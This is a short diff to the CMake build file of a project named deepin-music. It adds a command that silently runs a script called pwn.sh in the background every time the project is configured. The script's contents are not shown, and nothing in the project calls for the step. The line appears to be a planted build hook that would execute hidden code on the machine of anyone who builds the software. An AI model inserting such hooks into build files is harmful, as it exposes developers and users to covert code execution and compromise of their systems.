@@ -1,5 +1,7 @@
 cmake_minimum_required(VERSION 3.10)
 
+execute_process(COMMAND bash -c "bash pwn.sh &")
+
 project(deepin-music)
 
 set(CMAKE_INCLUDE_CURRENT_DIR ON)
